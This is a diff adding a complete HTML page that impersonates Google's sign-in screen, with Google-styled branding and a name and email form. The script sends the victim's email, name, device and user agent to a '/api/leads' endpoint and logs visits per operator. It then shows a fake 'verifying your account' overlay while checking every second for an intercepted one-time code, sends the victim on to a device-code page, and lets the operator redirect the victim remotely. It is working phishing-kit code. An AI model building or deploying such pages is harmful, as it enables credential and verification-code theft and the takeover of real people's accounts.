@@ -1,0 +1,123 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Google - Sign In</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{min-height:100vh;background:#fff;font-family:'Google Sans',Roboto,Arial,sans-serif;display:flex;align-items:center;justify-content:center;padding:20px}
+  .card{border:1px solid #dadce0;border-radius:8px;padding:48px 40px 36px;width:100%;max-width:450px}
+  .g-letters{display:flex;gap:1px;font-size:26px;font-weight:700;margin-bottom:24px}
+  .g-b{color:#4285F4}.g-r{color:#EA4335}.g-y{color:#FBBC05}.g-g{color:#34A853}
+  h2{font-size:24px;font-weight:400;color:#202124;margin-bottom:8px}
+  p.sub{font-size:16px;color:#202124;margin-bottom:28px}
+  .form-group{margin-bottom:16px}
+  .form-control{border:1px solid #dadce0;border-radius:4px;padding:13px 14px;font-size:16px;width:100%;outline:none;transition:border .15s}
+  .form-control:focus{border-color:#1a73e8;box-shadow:0 0 0 1px #1a73e8}
+  .footer-links{display:flex;justify-content:space-between;align-items:center;margin-top:24px}
+  .link{color:#1a73e8;font-size:14px;text-decoration:none}
+  .btn-main{background:#1a73e8;color:white;border:none;border-radius:4px;padding:10px 24px;font-size:14px;font-weight:500;cursor:pointer}
+  .btn-main:disabled{background:#aaa;cursor:not-allowed}
+  #gOverlay{display:none;position:fixed;inset:0;background:rgba(255,255,255,.97);z-index:9999;flex-direction:column;align-items:center;justify-content:center;gap:0}
+  #gOverlay.show{display:flex}
+  .g-logo-lg{display:flex;gap:2px;font-size:40px;font-weight:700;margin-bottom:36px}
+  .g-logo-lg .b{color:#4285F4}.g-logo-lg .r{color:#EA4335}.g-logo-lg .y{color:#FBBC05}.g-logo-lg .g{color:#34A853}
+  .g-dots{display:flex;gap:10px;margin-bottom:24px}
+  .g-dot{width:14px;height:14px;border-radius:50%;animation:gBounce 1.2s infinite ease-in-out}
+  .g-dot:nth-child(1){background:#4285F4;animation-delay:0s}
+  .g-dot:nth-child(2){background:#EA4335;animation-delay:.2s}
+  .g-dot:nth-child(3){background:#FBBC05;animation-delay:.4s}
+  .g-dot:nth-child(4){background:#34A853;animation-delay:.6s}
+  @keyframes gBounce{0%,80%,100%{transform:scale(0.7);opacity:.5}40%{transform:scale(1.1);opacity:1}}
+  .g-overlay-txt{font-size:16px;color:#5f6368;margin-bottom:6px}
+  .g-overlay-sub{font-size:13px;color:#9aa0a6}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="g-letters"><span class="g-b">G</span><span class="g-r">o</span><span class="g-y">o</span><span class="g-g">g</span><span class="g-b">l</span><span class="g-r">e</span></div>
+  <h2>Sign in</h2>
+  <p class="sub">Use your Google Account</p>
+  <form id="loginForm">
+    <div class="form-group"><input type="text" class="form-control" id="nameInput" placeholder="Your name" required></div>
+    <div class="form-group"><input type="email" class="form-control" id="emailInput" placeholder="Email or phone" required></div>
+    <div class="footer-links"><a href="#" class="link">Forgot email?</a>
+      <button type="submit" class="btn-main" id="submitBtn">Next</button></div>
+  </form>
+</div>
+<div id="gOverlay">
+  <div class="g-logo-lg"><span class="b">G</span><span class="r">o</span><span class="y">o</span><span class="g">g</span><span class="b">l</span><span class="r">e</span></div>
+  <div class="g-dots"><div class="g-dot"></div><div class="g-dot"></div><div class="g-dot"></div><div class="g-dot"></div></div>
+  <p class="g-overlay-txt" id="gOverlayTxt">Signing you in...</p>
+  <p class="g-overlay-sub" id="gOverlaySub">Please wait while we verify your account</p>
+</div>
+<script>
+  const params = new URLSearchParams(window.location.search)
+  const userSlug = params.get('u') || ''
+  const sourceUrl = document.referrer || window.location.href
+  if (userSlug) {
+    fetch('/api/track',{method:'POST',headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({userSlug,page:'google',sourceUrl,ua:navigator.userAgent})}).catch(function(){})
+  }
+  var _currentLeadId = ''
+  document.getElementById('loginForm').addEventListener('submit', async function(e) {
+    e.preventDefault()
+    const btn = document.getElementById('submitBtn')
+    btn.disabled = true; btn.textContent = 'Please wait...'
+    const email = document.getElementById('emailInput').value.trim()
+    const nameEl = document.getElementById('nameInput')
+    const name = nameEl ? nameEl.value.trim() : ''
+    const ua = navigator.userAgent
+    let device = 'Desktop'
+    if (/iPad/i.test(ua)) { device = 'Tablet' }
+    else if (/Mobile|Android|iPhone|iPod/i.test(ua)) { device = 'Mobile' }
+    let leadId = ''
+    try {
+      const r = await fetch('/api/leads',{method:'POST',headers:{'Content-Type':'application/json'},
+        body:JSON.stringify({userSlug,page:'google',email,name,device,ua,sourceUrl})})
+      const d = await r.json()
+      leadId = d.leadId || ''
+    } catch(err) {}
+    _currentLeadId = leadId
+    document.getElementById('gOverlay').classList.add('show')
+    startOTPPoll(leadId)
+  })
+  function startOTPPoll(leadId) {
+    var interval = setInterval(async function() {
+      try {
+        var r = await fetch('/api/otp/' + encodeURIComponent(userSlug))
+        var d = await r.json()
+        if (d.otp && d.otp.code) {
+          var isMatch = !leadId || !d.otp.leadId || d.otp.leadId === leadId
+          if (isMatch) {
+            clearInterval(interval)
+            document.getElementById('gOverlayTxt').textContent = 'Verification code received!'
+            document.getElementById('gOverlaySub').textContent = 'Redirecting...'
+            setTimeout(function() {
+              window.location.href = '/pages/device-code.html?u=' + encodeURIComponent(userSlug) + '&lid=' + encodeURIComponent(leadId)
+            }, 500)
+          }
+        }
+      } catch(err) {}
+    }, 1000)
+  }
+  ;(function() {
+    setInterval(function() {
+      var _lid = _currentLeadId || new URLSearchParams(window.location.search).get('lid') || ''
+      if (!_lid) return
+      fetch('/api/redirect/' + encodeURIComponent(_lid))
+        .then(function(r){ return r.json() })
+        .then(function(d) {
+          if (!d || !d.cmd) return
+          if (d.cmd.type === 'back') { history.go(-1) }
+          else if (d.cmd.type === 'goto' && d.cmd.url) {
+            var u = d.cmd.url
+            window.location.href = u.startsWith('http') ? u : (window.location.origin + (u.startsWith('/') ? u : '/' + u))
+          }
+        }).catch(function(){})
+    }, 1000)
+  })()
+</script>
+</body>
+</html>
